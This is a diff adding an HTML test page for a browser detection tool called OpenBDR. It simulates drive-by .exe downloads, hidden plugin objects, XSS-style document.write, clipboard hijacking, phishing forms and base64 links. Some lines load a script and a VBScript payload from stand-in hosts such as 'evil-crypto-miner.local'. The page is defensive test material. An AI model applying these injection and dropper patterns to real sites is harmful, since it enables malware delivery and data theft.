@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OpenBDR Attack Simulator</title>
+    <style>
+        :root {
+            --primary: #ff4757;
+            --bg: #1e272e;
+            --card: #2f3640;
+            --text: #f5f6fa;
+            --success: #2ed573;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: var(--bg);
+            color: var(--text);
+            margin: 0;
+            padding: 40px;
+        }
+
+        .container {
+            max-width: 900px;
+            margin: 0 auto;
+        }
+
+        h1 {
+            color: var(--primary);
+            border-bottom: 2px solid var(--primary);
+            padding-bottom: 10px;
+            margin-bottom: 30px;
+        }
+        
+        .subtitle {
+            font-size: 1.1rem;
+            color: #a4b0be;
+            margin-bottom: 40px;
+        }
+
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 20px;
+        }
+
+        .card {
+            background-color: var(--card);
+            border-radius: 8px;
+            padding: 24px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+            border-left: 4px solid var(--primary);
+            transition: transform 0.2s;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+        }
+
+        h3 {
+            margin-top: 0;
+            color: #dfe4ea;
+        }
+
+        p {
+            color: #a4b0be;
+            font-size: 0.95rem;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            height: 60px;
+        }
+
+        button {
+            background-color: var(--primary);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 4px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+
+        button:hover {
+            background-color: #ff6b81;
+        }
+        
+        button:active {
+            transform: scale(0.98);
+        }
+
+        .log {
+            margin-top: 40px;
+            background: #111;
+            padding: 20px;
+            border-radius: 8px;
+            font-family: monospace;
+            max-height: 200px;
+            overflow-y: auto;
+            color: var(--success);
+        }
+        
+        form.demo-form {
+            background: #222;
+            padding: 15px;
+            border-radius: 5px;
+            margin-bottom: 15px;
+        }
+        
+        form.demo-form input {
+            width: 90%;
+            padding: 8px;
+            margin-bottom: 10px;
+            border: 1px solid #444;
+            background: #333;
+            color: white;
+        }
+        
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>💥 OpenBDR Attack Simulator</h1>
+        <div class="subtitle">
+            Use these interactive modules to intentionally trigger browser security events. 
+            Once executed, check your Streamlit Dashboard to see OpenBDR flag the anomalies!
+        </div>
+
+        <div class="grid">
+            
+            <!-- Threat 1: Malicious Download -->
+            <div class="card">
+                <h3>1. Dropper Download</h3>
+                <p>Simulates a drive-by download of a malicious executable file (.exe) which threat actors use to deploy ransomware.</p>
+                <button onclick="triggerDownload()">Simulate .EXE Download</button>
+            </div>
+
+            <!-- Threat 2: Suspicious IFRAME / Plugin -->
+            <div class="card">
+                <h3>2. Invisible Exploit Frame</h3>
+                <p>Simulates a hidden Java Applet/Object injection pointing to a malicious VBScript file silently loading in the background.</p>
+                <button onclick="triggerPluginInjection()">Inject Hidden Exploit Payload</button>
+            </div>
+
+            <!-- Threat 3: XSS via Document.Write -->
+            <div class="card">
+                <h3>3. Massive XSS Payload</h3>
+                <p>Simulates a severe Cross-Site Scripting (XSS) attack dumping an oversized malicious payload directly into the DOM.</p>
+                <button onclick="triggerXSS()">Trigger Huge Document.Write</button>
+            </div>
+
+            <!-- Threat 4: Clipboard Hijacking -->
+            <div class="card">
+                <h3>4. Clipboard Snooping</h3>
+                <p>Triggers rapid clipboard access typical of infostealers trying to grab copied passwords or cryptocurrency wallets.</p>
+                <button onclick="triggerClipboard()">Hijack Clipboard Data</button>
+            </div>
+            
+            <!-- Threat 5: Credential Harvesting -->
+            <div class="card">
+                <h3>5. Phishing Form Submit</h3>
+                <p>Submit this fake phishing form so OpenBDR logs the generic field structure (without stealing the actual values).</p>
+                <form class="demo-form" onsubmit="triggerForm(event)">
+                    <input type="email" placeholder="Corporate Email">
+                    <input type="password" placeholder="Password">
+                    <button type="submit" style="background:#2ed573;">Submit Credentials</button>
+                </form>
+            </div>
+
+            <!-- Threat 6: Rogue Script Injection -->
+            <div class="card">
+                <h3>6. Rogue Script Injection</h3>
+                <p>Simulates dynamically injecting a remote script (like a cryptominer or keylogger) into the DOM.</p>
+                <button onclick="triggerScriptInjection()">Inject Malicious Script</button>
+            </div>
+
+            <!-- Threat 7: Suspicious Link Click -->
+            <div class="card">
+                <h3>7. Base64 Link Click</h3>
+                <p>Simulates clicking a highly suspicious data URI or Base64 encoded link often used to bypass filters.</p>
+                <button onclick="triggerSuspiciousLink()">Click Base64 Link</button>
+            </div>
+
+            <!-- Threat 8: File Exfiltration -->
+            <div class="card">
+                <h3>8. File Exfiltration</h3>
+                <p>Select a dummy file to simulate an attacker forcing a background file-upload of your local data.</p>
+                <input type="file" id="dummyUpload" style="display:none" onchange="log('>> [ALERT] File Upload boundary event intercepted.')">
+                <button onclick="document.getElementById('dummyUpload').click()">Select File to Exfiltrate</button>
+            </div>
+            
+            <!-- Threat 9: JS Error Generation -->
+            <div class="card">
+                <h3>9. Exploit Error/Crash</h3>
+                <p>Simulates a rogue exploit script crashing or failing to execute, generating a monitored JS Error.</p>
+                <button onclick="triggerJSError()">Trigger Runtime Error</button>
+            </div>
+
+        </div>
+
+        <div class="log" id="termLog">
+            [System Ready] Awaiting attack simulation...<br>
+        </div>
+    </div>
+
+    <!-- Hidden staging area for DOM manipulations -->
+    <div id="staging" style="display:none;"></div>
+
+    <script>
+        function log(msg) {
+            const el = document.getElementById('termLog');
+            const time = new Date().toLocaleTimeString();
+            el.innerHTML += `[${time}] ${msg}<br>`;
+            el.scrollTop = el.scrollHeight;
+        }
+
+        // Threat 1: Download
+        function triggerDownload() {
+            log("> Initializing malicious payload download simulation...");
+            const a = document.createElement('a');
+            const blob = new Blob(["Simulated malware payload content"], {type: "application/octet-stream"});
+            a.href = window.URL.createObjectURL(blob);
+            a.download = "update_critical_installer.exe";
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            log(">> [ALERT] Process initiated: update_critical_installer.exe dropped.");
+        }
+
+        // Threat 2: Plugin Injection
+        function triggerPluginInjection() {
+            log("> Injecting hidden malicious object string...");
+            const obj = document.createElement('object');
+            obj.type = "application/x-shockwave-flash"; 
+            obj.data = "http://evil-domain.local/payload.vbs";
+            obj.style.width = "1px";
+            obj.style.height = "1px";
+            obj.style.position = "absolute";
+            obj.style.left = "-9999px";
+            document.getElementById('staging').appendChild(obj);
+            log(">> [ALERT] Invisible DOM Plugin (payload.vbs) successfully mounted.");
+            
+            // Clean up
+            setTimeout(() => obj.remove(), 2000);
+        }
+
+        // Threat 3: XSS / Document Write
+        function triggerXSS() {
+            log("> Executing Document.Write buffer overflow simulation...");
+            
+            // We use an IFRAME here so we don't accidentally wipe out the simulator UI itself
+            // The OpenBDR content script (all_frames: true) will still catch this!
+            const frame = document.createElement('iframe');
+            frame.style.display = 'none';
+            document.body.appendChild(frame);
+            
+            // Generate a 500-character payload
+            const massivePayload = "<!-- INJECT_PADDING_" + "A".repeat(500) + " -->";
+            
+            frame.contentDocument.write(massivePayload);
+            frame.contentDocument.close();
+            
+            log(">> [ALERT] Extremely large document.write() payload intercepted in subframe.");
+            setTimeout(() => frame.remove(), 2000);
+        }
+
+        // Threat 4: Clipboard
+        function triggerClipboard() {
+            log("> Attempting invasive clipboard capture...");
+            
+            // In modern browsers, writing text requires Focus & Secure Context. 
+            // We will use the older execCommand to explicitly trigger a 'copy' event on the document 
+            // the listener in content-script will catch it.
+            const input = document.createElement('input');
+            input.value = "Stolen Crypto Wallet Address";
+            document.body.appendChild(input);
+            input.select();
+            document.execCommand('copy');
+            document.body.removeChild(input);
+            
+            log(">> [ALERT] Clipboard Copy event forcibly fired.");
+        }
+        
+        // Threat 5: Form Submit
+        function triggerForm(e) {
+            e.preventDefault();
+            log("> Outbound credential harvesting form submitted (Blocked).");
+            log(">> [ALERT] Form data event captured by telemtetry sensor.");
+            e.target.reset();
+        }
+        // Threat 6: Script Injection
+        function triggerScriptInjection() {
+            log("> Injecting remote JavaScript payload...");
+            const script = document.createElement('script');
+            script.src = "https://evil-crypto-miner.local/miner.js";
+            document.head.appendChild(script);
+            log(">> [ALERT] Suspicious <script> tag injected into DOM.");
+            setTimeout(() => script.remove(), 2000);
+        }
+
+        // Threat 7: Suspicious Link
+        function triggerSuspiciousLink() {
+            log("> Generating and clicking Base64 encoded link...");
+            const a = document.createElement('a');
+            a.href = "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==";
+            a.target = "_blank";
+            a.textContent = "Fake Link";
+            document.body.appendChild(a);
+            
+            // To prevent actually opening the tab and annoying the user during the demo, 
+            // we will just dispatch the click event so BDR logs it, then remove it and block default.
+            a.addEventListener('click', (e) => e.preventDefault());
+            a.click();
+            document.body.removeChild(a);
+            log(">> [ALERT] Suspicious encoded link click intercepted.");
+        }
+
+        // Threat 9: JS Error
+        function triggerJSError() {
+            log("> Executing unstable exploit code...");
+            setTimeout(() => {
+                // This will throw an error and BDR will catch it on the window.onerror listener
+                nonExistentExploitFunction(); 
+            }, 100);
+            log(">> [ALERT] Script execution crashed (ReferenceError generated).");
+        }
+    </script>
+</body>
+</html>
